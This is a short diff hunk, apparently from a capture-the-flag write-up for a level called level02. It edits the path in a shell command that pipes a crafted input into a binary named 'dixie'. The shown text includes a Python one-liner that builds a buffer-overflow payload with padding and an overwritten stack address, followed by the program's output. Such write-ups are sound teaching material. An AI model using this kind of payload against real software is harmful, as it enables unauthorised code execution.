@@ -117,7 +117,7 @@ Let's try to use the address given by the program + a little offset to try to po
 ```shell
 python3 -c 'import sys; sys.stdout.buffer.write(b"A" * 8 + b"\x7a\xe4\xff\xff\xff\x7f\x00\x00" + b"A" * 48 + b"\x00")' > input
 
-(cat input; cat) | ./dixie
+(cat input; cat) | /home/level02/dixie
   [FLATLINE] The Dixie Flatline lives again.
   [FLATLINE] ROM construct v3.0 — memory interface ready.
   [FLATLINE] Ready: [FLATLINE] Record 0 stored. Checksum: 5a55e665
